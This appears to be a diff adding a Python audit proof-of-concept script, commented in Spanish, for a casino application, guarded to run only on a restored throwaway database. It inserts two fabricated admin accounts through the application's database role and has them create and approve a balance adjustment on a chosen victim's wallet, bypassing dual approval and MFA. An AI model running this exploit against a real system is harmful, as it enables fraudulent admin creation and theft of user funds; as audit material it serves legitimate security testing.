@@ -1,0 +1,65 @@
+"""Auditoria: pruebas de concepto SOLO sobre la copia restaurada (vogel_casino_restore) en el proyecto aislado."""
+
+import asyncio
+import os
+import uuid
+
+from sqlalchemy import text
+
+from app.db.session import get_sessionmaker
+from app.modules.admin_ops.service import AdminRequests
+from app.modules.game_engine import verify as rounds_verify
+from app.modules.game_engine.registry import GameRegistry, get_registry
+from app.modules.wallet import service
+from app.modules.wallet.verify import verify_ledger
+
+assert os.environ["DB_NAME"] == "vogel_casino_restore", "solo la copia desechable"
+
+
+async def scalar(sql: str, **p):
+    async with get_sessionmaker()() as db:
+        return (await db.execute(text(sql), p)).scalar()
+
+
+async def checks(label: str) -> None:
+    async with get_sessionmaker()() as db:
+        rep = await verify_ledger(db)
+    async with get_sessionmaker()() as db:
+        rr = await rounds_verify.verify_rounds(db, get_registry(), stale_after_seconds=10**9, require_fairness=True)
+    print(f"  [{label}] verify-ledger ok={rep.ok} hallazgos={len(rep.findings)} | verify-rounds hallazgos={len(rr.findings)}")
+
+
+async def main() -> None:
+    print("rol conectado:", await scalar("select current_user"), "| base:", await scalar("select current_database()"))
+    victim = await scalar("select w.user_id from wallets w join users u on u.id=w.user_id where w.available between 100 and 900000 and w.reserved=0 and w.surplus=0 order by w.user_id desc limit 1")
+    async with get_sessionmaker()() as db:
+        await db.execute(text("update users set status='active' where id=:u"), {"u": victim})
+        await db.commit()
+    async def bal():
+        return await scalar("select available + surplus + reserved from wallets where user_id=:u", u=victim)
+    # PoC 2: el rol de la aplicacion fabrica dos administradores y se aprueba a si mismo
+    admins = [uuid.uuid4(), uuid.uuid4()]
+    async with get_sessionmaker()() as db:
+        for a in admins:
+            await db.execute(
+                text("insert into users (id,email,password_hash,status,age_confirmed_at,email_verified_at) "
+                     "values (:i,:e,'x','active',now(),now())"),
+                {"i": a, "e": f"poc-{a}@prueba.invalid"},
+            )
+            await db.execute(text("insert into user_roles (user_id,role) values (:i,'admin')"), {"i": a})
+        await db.commit()
+    before = await bal()
+    svc = AdminRequests()
+    req, _ = await svc.create(requester=admins[0], kind="adjust", target_user=victim, amount=500, target_tx=None,
+                              reason="prueba de concepto de auditoria", request_key=f"poc-{uuid.uuid4().hex}")
+    digest = bytes(await scalar("select payload_hash from admin_requests where id=:i", i=req)).hex()
+    try:
+        await svc.approve(actor=admins[1], rid=req, reviewed_hash=digest)
+        print(f"PoC-2 doble aprobacion fabricada ACEPTADA: patrimonio {before} -> {await bal()} (sin MFA ni sesion)")
+    except Exception as exc:  # noqa: BLE001
+        print("PoC-2 rechazada:", type(exc).__name__, str(exc)[:200])
+    await checks("tras PoC-2")
+
+
+
+asyncio.run(main())
